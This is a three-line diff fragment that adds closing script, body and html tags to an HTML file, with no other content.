+</script>
+</body>
+</html>
